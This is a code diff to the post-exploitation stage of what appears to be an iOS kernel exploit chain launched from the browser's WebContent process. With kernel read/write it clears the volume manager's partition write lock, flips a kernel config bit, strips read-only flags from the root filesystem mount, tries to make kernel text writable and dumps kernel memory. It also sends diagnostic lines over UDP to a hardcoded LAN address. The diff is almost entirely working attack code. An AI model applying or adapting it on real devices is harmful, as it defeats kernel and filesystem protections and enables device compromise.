@@ -44,7 +44,16 @@ extern char **environ;
 #define TESSERA_CHAINPROBE 0
 #endif
 #ifndef TESSERA_TEXTPATCH
-#define TESSERA_TEXTPATCH 1
+#define TESSERA_TEXTPATCH 0
+#endif
+#ifndef TESSERA_LWVMFIX
+#define TESSERA_LWVMFIX 1
+#endif
+#ifndef TESSERA_NOMOUNT
+#define TESSERA_NOMOUNT 1
+#endif
+#ifndef TESSERA_JDIAG
+#define TESSERA_JDIAG 0
 #endif
 static int kvread32(task_t, kptr_t, uint32_t *);
 static int kvwrite32(task_t, kptr_t, uint32_t);
@@ -438,7 +447,8 @@ extern void syslog(int pri, const char *fmt, ...);
    (same origin, so the WebContent sandbox allows it).  Sending each TESS
    line as a GET lands it in the Mac's httpd log immediately, independent of
    the USB syslog stream, and survives a panic/reboot. */
-static void tf_netlog(const char *line)
+static int g_netlog_on;
+static void tf_netlog_raw(const char *line)
 {
     /* UDP: no handshake, no listen backlog, no blocking.  The exploit
        already uses UDP sockets in WebContent, and datagrams still leave the
@@ -454,6 +464,12 @@ static void tf_netlog(const char *line)
     sa.sin_addr.s_addr = htonl(0xC0A808F9u);   /* <LAN-IP> */
     (void)sendto(fd, line, strlen(line), 0, (struct sockaddr *)&sa, sizeof sa);
     close(fd);
+}
+
+static void tf_netlog(const char *line)
+{
+    if (!g_netlog_on) return;
+    tf_netlog_raw(line);
 }
 
 static void tf_mlog(const char *line)
@@ -1664,6 +1680,21 @@ static void tf_chainprobe(uint32_t tp)
                     }
                 }
             }
+            if (o >= 0x80000000u) {
+                unsigned char cb[0x200];
+                memset(cb, 0, sizeof cb);
+                if (kread(o, cb, sizeof cb) == (size_t)sizeof cb) {
+                    for (int row = 0; row < 0x200; row += 16) {
+                        snprintf(l, sizeof l,
+                                 "chainprobe obj %s d=%d %02x: %02x%02x%02x%02x %02x%02x%02x%02x %02x%02x%02x%02x %02x%02x%02x%02x",
+                                 bsd, d, row, cb[row],cb[row+1],cb[row+2],cb[row+3],
+                                 cb[row+4],cb[row+5],cb[row+6],cb[row+7],
+                                 cb[row+8],cb[row+9],cb[row+10],cb[row+11],
+                                 cb[row+12],cb[row+13],cb[row+14],cb[row+15]);
+                        tf_mlog(l);
+                    }
+                }
+            }
             io_service_t par = 0;
             kern_return_t gr = IORegistryEntryGetParentEntry(cur, "IOService", &par);
             IOObjectRelease(cur);
@@ -1677,9 +1708,88 @@ static void tf_chainprobe(uint32_t tp)
 }
 #endif
 
+#if TESSERA_LWVMFIX
+static void tf_lwvm_fix(uint32_t tp)
+{
+    char l[220], bsd[64];
+    io_iterator_t it = 0;
+    if (IOServiceGetMatchingServices(kIOMasterPortDefault,
+            IOServiceMatching("IOMedia"), &it) != KERN_SUCCESS) return;
+    io_service_t m;
+    while ((m = IOIteratorNext(it))) {
+        bsd[0] = 0;
+        CFStringRef key = CFStringCreateWithCString(kCFAllocatorDefault, "BSD Name", TESSERA_CFUTF8);
+        if (key) {
+            CFTypeRef v = IORegistryEntryCreateCFProperty(m, key, kCFAllocatorDefault, 0);
+            if (v) {
+                if (CFGetTypeID(v) == CFStringGetTypeID())
+                    CFStringGetCString(v, bsd, sizeof bsd, TESSERA_CFUTF8);
+                CFRelease(v);
+            }
+            CFRelease(key);
+        }
+        if (strcmp(bsd, "disk0s1s1") != 0) {
+            IOObjectRelease(m);
+            continue;
+        }
+        io_service_t cur = m;
+        uint32_t mgr = 0;
+        for (int d = 0; d < 6 && cur; d++) {
+            char cls[128];
+            memset(cls, 0, sizeof cls);
+            IOObjectGetClass(cur, cls);
+            if (strcmp(cls, "LightweightVolumeManager") == 0) {
+                uintptr_t pk = find_port(cur, task_self_addr());
+                if (pk >= 0x80000000u) mgr = (uint32_t)kread_uintptr(pk + 0x48);
+                break;
+            }
+            io_service_t par = 0;
+            kern_return_t gr = IORegistryEntryGetParentEntry(cur, "IOService", &par);
+            IOObjectRelease(cur);
+            cur = 0;
+            if (gr != KERN_SUCCESS) break;
+            cur = par;
+        }
+        if (cur) IOObjectRelease(cur);
+        snprintf(l, sizeof l, "lwvmfix: manager=0x%x", mgr);
+        tf_mlog(l);
+        if (mgr >= 0x80000000u) {
+            uint32_t cnt = 0;
+            kvread32(tp, mgr + 0x100, &cnt);
+            snprintf(l, sizeof l, "lwvmfix: partition count=%u", cnt);
+            tf_mlog(l);
+            for (uint32_t i = 0; i < cnt && i < 8; i++) {
+                uint32_t p = 0, base = 0, size = 0, fl = 0;
+                if (kvread32(tp, mgr + 0x104 + i * 4, &p) != 0 || p < 0x80000000u)
+                    continue;
+                kvread32(tp, p + 0x0c, &base);
+                kvread32(tp, p + 0x10, &size);
+                kvread32(tp, p + 0x20, &fl);
+                snprintf(l, sizeof l, "lwvmfix: part[%u]=0x%x base=0x%x size=0x%x b20=%u",
+                         i, p, base, size, fl & 0xff);
+                tf_mlog(l);
+                if (base == 0x6000u && (fl & 0xff) != 0) {
+                    unsigned char z = 0;
+                    size_t wr = kwrite((kptr_t)(p + 0x20), &z, 1);
+                    uint32_t now = 0;
+                    kvread32(tp, p + 0x20, &now);
+                    snprintf(l, sizeof l, "lwvmfix: CLEARED part[%u] write=%zu now=%u",
+                             i, wr, now & 0xff);
+                    tf_mlog(l);
+                    tf_mark("lwvmfix", "cleared");
+                }
+            }
+        }
+        break;
+    }
+    IOObjectRelease(it);
+}
+#endif
+
 __attribute__((visibility("default")))
 int tessera_run(unsigned char *data, unsigned len)
 {
+    tf_netlog_raw("boot-entry");
     tf_mlog("phase entry: begin");
     tf_mark("entry", "pre");
 #if TESSERA_IOPROBE
@@ -1699,6 +1809,57 @@ int tessera_run(unsigned char *data, unsigned len)
     if (getuid() != 0 || geteuid() != 0) return tf_fail(-3, "root-credentials");
     tf_mark("root", "post");
     tf_mlog("phase root: tfp0, kernel credentials, and root mount verified");
+    {
+        char lr[96];
+        snprintf(lr, sizeof lr, "boot-root tp=0x%x kb=0x%x", (unsigned)tp, (unsigned)kb);
+        tf_netlog_raw(lr);
+    }
+#if TESSERA_NOMOUNT
+    g_netlog_on = 1;
+    tf_mlog("nomount: netlog on early (no mount call)");
+#endif
+#if TESSERA_LWVMFIX
+    tf_mlog("lwvmfix: begin (pre-mount, netlog off)");
+    tf_lwvm_fix((uint32_t)tp);
+    tf_mlog("lwvmfix: pre-mount done");
+    {
+        char lp[160];
+        uint32_t ksp = kslide_of(kb);
+        uint32_t cfg = 0;
+        if (kvread32(tp, ksp + 0x80454a68u, &cfg) == 0) {
+            snprintf(lp, sizeof lp, "peic: config=0x%08x bit0=%u", cfg, cfg & 1u);
+            tf_mlog(lp);
+            if ((cfg & 1u) == 0) {
+                uint32_t now = 0;
+                int wr = kvwrite32(tp, ksp + 0x80454a68u, cfg | 1u);
+                kvread32(tp, ksp + 0x80454a68u, &now);
+                snprintf(lp, sizeof lp, "peic: SET bit0 w=%d config=0x%08x->0x%08x", wr, cfg, now);
+                tf_mlog(lp);
+            }
+        } else {
+            snprintf(lp, sizeof lp, "peic: config unreadable");
+            tf_mlog(lp);
+        }
+    }
+    {
+        char lb[200];
+        uint32_t ksb = kslide_of(kb);
+        uint32_t bp = 0;
+        if (kvread32(tp, ksb + 0x80454b18u, &bp) == 0 && bp >= 0x80000000u) {
+            unsigned char ab[96];
+            memset(ab, 0, sizeof ab);
+            size_t got = kread(bp + 0x38, ab, sizeof ab);
+            char txt[130]; size_t o = 0;
+            for (size_t i = 0; i < sizeof ab && o < sizeof txt - 1; i++) {
+                unsigned char c = ab[i];
+                txt[o++] = (c >= 32 && c < 127) ? (char)c : '.';
+            }
+            txt[o] = 0;
+            snprintf(lb, sizeof lb, "bootargs ptr=0x%x got=%zu '%s'", bp, got, txt);
+        } else snprintf(lb, sizeof lb, "bootargs ptr=0x%x unreadable", bp);
+        tf_mlog(lb);
+    }
+#endif
 #if TESSERA_TEXTPATCH
     {
         char l[200];
@@ -1744,8 +1905,35 @@ int tessera_run(unsigned char *data, unsigned len)
     tf_mlog("phase stage: all payload files verified");
 
     tf_mark("mount", "pre");
+#if TESSERA_NOMOUNT
+    /* The rootfs is already mounted (read-only).  mount(2) with the LwVM
+       lock cleared does real writes and does not return inside the
+       exploit's ~30 s window, so skip it: take hfsmp from the root mount
+       struct and clear the two read-only flags in memory, then issue one
+       journaled write. */
+    {
+        uint32_t hm = 0;
+        if (kvread32(tp, mp + 0x8b4, &hm) != 0 || hm < 0x80000000u)
+            return tf_fail(-9, "nomount-hfsmp");
+        hfsmp = hm;
+    }
+    {
+        char l[220];
+        uint32_t hf = 0, mf = 0, hf2 = 0, mf2 = 0;
+        kvread32(tp, hfsmp + 0x00, &hf);
+        kvread32(tp, mp + 0x38, &mf);
+        kvwrite32(tp, hfsmp + 0x00, hf & ~0x1u);   /* HFS_READ_ONLY */
+        kvwrite32(tp, mp + 0x38, mf & ~0x1u);      /* MNT_RDONLY */
+        kvread32(tp, hfsmp + 0x00, &hf2);
+        kvread32(tp, mp + 0x38, &mf2);
+        snprintf(l, sizeof l, "nomount: hfs_flags 0x%x->0x%x mnt_flag 0x%x->0x%x",
+                 hf, hf2, mf, mf2);
+        tf_mlog(l);
+    }
+#else
     r = tf_mount_upgrade(tp, kb, mp, &hfsmp);
     if (r != 0) return tf_fail(r, "mount-upgrade");
+#endif
     uint32_t sig = 0, J = 0;
     kvread32(tp, hfsmp + 0xb0, &sig);
     kvread32(tp, hfsmp + 0x3bc, &J);
@@ -1758,6 +1946,22 @@ int tessera_run(unsigned char *data, unsigned len)
     if ((sig & 0xffffu) != 0x482bu || J < 0x80000000u)
         return tf_fail(-7, "hfs-validate");
     tf_mark("mount", "post");
+
+    /* The mount succeeded with the write lock still set (its writes were
+       refused quickly).  Enable the UDP log channel only now: socket traffic
+       in the exploit's corrupted IPC space is what made mount(2) hang in
+       n=74/76/79.  Then clear the LwVM per-partition write lock and probe
+       whether the prelinked text page can be made RW (maxprot=3). */
+    g_netlog_on = 1;
+    tf_mlog("netlog: udp on");
+    {
+        char l2[160];
+        uint32_t ks = kslide_of(kb);
+        kern_return_t pp = mach_vm_protect(tp, (mach_vm_address_t)(ks + 0x80cca000u),
+                                           0x1000, 0, 3);
+        snprintf(l2, sizeof l2, "protect rw: prelink=0x%x", pp);
+        tf_mlog(l2);
+    }
 
 #if TESSERA_JPROBE
     {
@@ -1772,6 +1976,7 @@ int tessera_run(unsigned char *data, unsigned len)
         /* The object the mounted device actually writes through: read the
            IOMediaBSDClient minor slot from the HFS devvp's dev_t.  This is
            the live media, independent of any IOKit enumeration guess. */
+#if TESSERA_JDIAG
         dev_open_log(tp, hfsmp, ksj, "jprobe");
         {
             struct tf_dev_open ds;
@@ -1902,6 +2107,8 @@ int tessera_run(unsigned char *data, unsigned len)
                 }
             }
         }
+
+#endif
 
         /* GLM: free experiments.  mach_vm_protect on kernel text is a clean
            kern_return_t in every outcome (no fault path), so it tells us
